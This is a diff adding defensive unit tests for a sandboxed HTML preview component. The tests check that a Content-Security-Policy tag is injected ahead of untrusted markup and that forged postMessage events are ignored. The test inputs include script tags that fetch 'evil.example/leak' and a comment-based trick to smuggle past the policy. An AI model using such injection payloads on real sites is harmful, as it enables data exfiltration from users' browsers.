@@ -203,4 +203,68 @@ describe('RichVisualBlock helpers', () => {
     expect(asciiParsed?.label).toBe('上下文工程')
     expect(asciiParsed?.children).toHaveLength(2)
   })
+
+  it('always injects an active, uncommented CSP meta tag before untrusted HTML', () => {
+    const bareDoctype = buildSandboxedHtml(
+      '<!doctype html><div>hi</div><script>fetch("https://evil.example/leak")</script>',
+      'visual-html',
+      'f-bare',
+      false,
+    )
+    expect(bareDoctype).toMatch(/^<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="default-src 'none'/)
+    expect(bareDoctype.indexOf('Content-Security-Policy')).toBeLessThan(bareDoctype.indexOf('<script>'))
+
+    const commentSmuggle = buildSandboxedHtml(
+      '<!doctype html><!--<head>--><script>fetch("https://evil.example/leak")</script>',
+      'visual-html',
+      'f-comment',
+      true,
+    )
+    expect(commentSmuggle).toMatch(/^<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="default-src 'none'/)
+    expect(commentSmuggle).not.toContain('<!--<head><meta')
+    expect(commentSmuggle.indexOf('Content-Security-Policy')).toBeLessThan(commentSmuggle.indexOf('<script>'))
+
+    const scriptBeforeHead = buildSandboxedHtml(
+      '<!doctype html><script>fetch("https://evil.example/leak")</script><head></head>',
+      'visual-html',
+      'f-before',
+      false,
+    )
+    expect(scriptBeforeHead.indexOf('Content-Security-Policy')).toBeLessThan(scriptBeforeHead.indexOf('<script>'))
+  })
+
+  it('ignores forged postMessage height events whose source is not the card iframe', () => {
+    const origCreate = URL.createObjectURL
+    const origRevoke = URL.revokeObjectURL
+    URL.createObjectURL = () => 'blob:mock-frame'
+    URL.revokeObjectURL = () => {}
+    const host = document.createElement('div')
+    document.body.appendChild(host)
+    const root = createRoot(host)
+    try {
+      act(() => {
+        root.render(
+          <RichVisualBlock lang="visual-html" code="<div class='mx-widget'>Hi</div>" kind="html" autoPreview={true}>
+            <code>{'<div class="mx-widget">Hi</div>'}</code>
+          </RichVisualBlock>,
+        )
+      })
+      const iframe = host.querySelector('iframe')!
+      expect(iframe).not.toBeNull()
+      expect(iframe.style.height).toBe('320px')
+
+      act(() => {
+        window.dispatchEvent(new MessageEvent('message', {
+          data: { type: 'mx-visual-height', id: 'anything', height: 700 },
+          source: window,
+        }))
+      })
+      expect(iframe.style.height).toBe('320px')
+    } finally {
+      act(() => root.unmount())
+      host.remove()
+      URL.createObjectURL = origCreate
+      URL.revokeObjectURL = origRevoke
+    }
+  })
 })
